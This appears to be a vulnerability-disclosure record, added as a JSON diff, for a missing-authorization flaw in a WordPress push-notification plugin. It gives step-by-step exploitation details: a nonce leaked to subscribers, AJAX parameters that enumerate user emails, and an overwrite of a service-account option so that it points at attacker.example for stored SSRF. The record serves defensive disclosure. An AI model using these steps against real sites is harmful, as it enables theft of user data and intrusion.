@@ -1,0 +1,71 @@
+{
+  "cvss": 7.1,
+  "cwe": "CWE-862",
+  "venue": "Patchstack-mVDP",
+  "id": "abcd7b951e13d5b4",
+  "target": "push-notification-for-post-and-buddypress",
+  "version": "3.20",
+  "vuln_class": "broken_access_control",
+  "finding": "BROKEN_ACCESS_CONTROL via update_option('pnfpb_sa_json_data', $file_content) ; get_users()->wp_send_json()",
+  "status": "Confirmed",
+  "verdict": "confirmed",
+  "confidence": "high",
+  "severity_hint": "7.1 (CVSS3.1 AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:H/A:N) - CWE-862 missing authorization",
+  "file": "admin/ajax_routines/pnfpb_admin_notice_ajax.php",
+  "line": 36,
+  "code": "wp_ajax_icpushadmincallback handler: nonce('icpushadmincallback')+is_user_logged_in() only; NO current_user_can. Branch pnfpb_service_account_upload -> update_option('pnfpb_sa_json_data',$_FILES file content); branch pnfpb_ondemand_push_select_user -> get_users(search=*term*, fields ID/display_name/user_email)->wp_send_json.",
+  "source": "\\$_FILES['file'] / \\$_POST['pnfpb_ic_on_demand_push_select_user'] (subscriber)",
+  "sink": "update_option('pnfpb_sa_json_data', $file_content) ; get_users()->wp_send_json()",
+  "guards": "wp_verify_nonce('icpushadmincallback') + is_user_logged_in(); nonce is generated+localized to EVERY logged-in user via admin_enqueue_scripts hook PNFPB_ic_admin_push_notification_scripts() (no \\$hook param, no current_user_can/get_current_screen/early-return before wp_create_nonce at pnfpb_push_notification.php:2526). NO capability check anywhere.",
+  "engines": [
+    "engine1-fanout",
+    "engine1-verify",
+    "engine3-dynamic"
+  ],
+  "agreement": "high",
+  "rationale": "Any authenticated user (subscriber) can, using a nonce handed to them on any wp-admin page (e.g. profile.php), POST action=icpushadmincallback to admin-ajax.php with: (1) calltype=pnfpb_ondemand_push_select_user -> dump every user's ID/login/email (PII, CWE-200); (2) calltype=pnfpb_service_account_upload + \\$_FILES[file] -> overwrite option pnfpb_sa_json_data (Firebase service-account JSON, CWE-862). CHAIN: pnfpb_sa_json_data is json_decode'd and its token_uri used as destination of wp_remote_post (unsafe variant, no wp_http_validate_url) in the httpv1 send routines (pnfpb_push_notification.php:6120 etc.) -> stored/2nd-order SSRF + push-channel hijack to attacker Firebase project. Dynamically confirmed in lab WP: subscriber poc_sub extracted valid nonce e2c606c28c from profile.php, enumerated all 11 users incl admin research@localhost.test, and overwrote pnfpb_sa_json_data with attacker token_uri http://attacker.example/collect.",
+  "diff": "Add capability gate at top of each branch, e.g. if(!current_user_can('manage_options')){wp_die('forbidden',403);} before nonce/handler logic in admin/ajax_routines/pnfpb_admin_notice_ajax.php.",
+  "verification": [
+    "dynamic: subscriber session -> profile.php exposes pnfpb_nonce; email enum returned 11 users incl admin; option pnfpb_sa_json_data overwritten with attacker JSON (verified via wp option get)"
+  ],
+  "dynamic": {
+    "verdict": "confirmed",
+    "evidence": "lab WP 7.x, subscriber poc_sub(ID175): nonce e2c606c28c from /wp-admin/profile.php; branch2 dumped 11 users incl admin research@localhost.test; branch1 overwrote pnfpb_sa_json_data -> {token_uri:http://attacker.example/collect}",
+    "escalation_attempted": "Traced subscriber primitive to read/use points: (1) overwritten option pnfpb_sa_json_data -> json_decode -> wp_remote_post($key['token_uri']) in the httpv1/send routines (pnfpb_push_notification.php:6120 etc.) = UNSAFE variant (no wp_http_validate_url) -> stored/2nd-order SSRF + push-channel hijack (attacker Firebase project); fires on next push send. (2) enumeration branch -> all users' login+email disclosure. Escalation documented; further privilege gain beyond subscriber not available from this handler."
+  },
+  "patch": "add an authorization guard: current_user_can(...) / check_ajax_referer(...) / post_password_required() before the sensitive operation",
+  "rule_id": "manual-mvdp-37467",
+  "wordpress": "",
+  "php": "",
+  "docker_image": "",
+  "plugin_sha256": "",
+  "os": "",
+  "first_seen": "2026-08-25T04:41:14.335213+00:00",
+  "updated_at": "2026-08-25T04:57:02.394470+00:00",
+  "attempts": 1,
+  "history": [
+    {
+      "at": "2026-08-25T04:44:47.009651+00:00",
+      "engine": "engine6-cve",
+      "verdict": "probably_new",
+      "evidence": "Read 2.11 and 2.12 source of admin/ajax_routines/pnfpb_admin_notice_ajax.php. CVE-2025-23771 (<=2.11 unauth Missing Authorization / settings update) was the ELSE branch (update_option PNFBP_admin_notice) which had NO nonce in 2.11; 2.12 fixed it by adding a nonce at line 47 - that path is closed in 3.20. My finding is DIFFERENT: (1) the pnfpb_service_account_upload branch (update_option pnfpb_sa_json_data) has been nonce-only + is_user_logged_in with NO current_user_can since <=2.11 and was never in 23771 scope (it already had a nonce, so was never the unauth CVE); (2) the pnfpb_ondemand_push_select_user user-enumeration branch is NEW code added AFTER 2.12 (absent in 2.11/2.12). Both remain subscriber-exploitable in current 3.20 because the nonce is localized to every logged-in user via admin_enqueue_scripts (no cap gate). No public advisory (Patchstack/Wordfence/WPScan/NVD) covers 3.x subscriber missing-authorization / service-account overwrite / user enumeration - latest BAC advisory is CVE-2025-23771 (<=2.11). Verdict: probably_new (distinct defect, current-version 0-day)."
+    },
+    {
+      "at": "2026-08-25T04:57:02.394486+00:00",
+      "engine": "manual",
+      "verdict": "chain",
+      "evidence": "Traced subscriber primitive to read/use points: (1) overwritten option pnfpb_sa_json_data -> json_decode -> wp_remote_post($key['token_uri']) in the httpv1/send routines (pnfpb_push_notification.php:6"
+    }
+  ],
+  "cve_due_diligence": {
+    "checked_at": "2026-08-25T04:44:47.009631+00:00",
+    "sources": [
+      "nvd"
+    ],
+    "verdict": "probably_new",
+    "depth": "source",
+    "cve": "",
+    "evidence": "Read 2.11 and 2.12 source of admin/ajax_routines/pnfpb_admin_notice_ajax.php. CVE-2025-23771 (<=2.11 unauth Missing Authorization / settings update) was the ELSE branch (update_option PNFBP_admin_notice) which had NO nonce in 2.11; 2.12 fixed it by adding a nonce at line 47 - that path is closed in 3.20. My finding is DIFFERENT: (1) the pnfpb_service_account_upload branch (update_option pnfpb_sa_json_data) has been nonce-only + is_user_logged_in with NO current_user_can since <=2.11 and was never in 23771 scope (it already had a nonce, so was never the unauth CVE); (2) the pnfpb_ondemand_push_select_user user-enumeration branch is NEW code added AFTER 2.12 (absent in 2.11/2.12). Both remain subscriber-exploitable in current 3.20 because the nonce is localized to every logged-in user via admin_enqueue_scripts (no cap gate). No public advisory (Patchstack/Wordfence/WPScan/NVD) covers 3.x subscriber missing-authorization / service-account overwrite / user enumeration - latest BAC advisory is CVE-2025-23771 (<=2.11). Verdict: probably_new (distinct defect, current-version 0-day).",
+    "candidates": []
+  }
+}
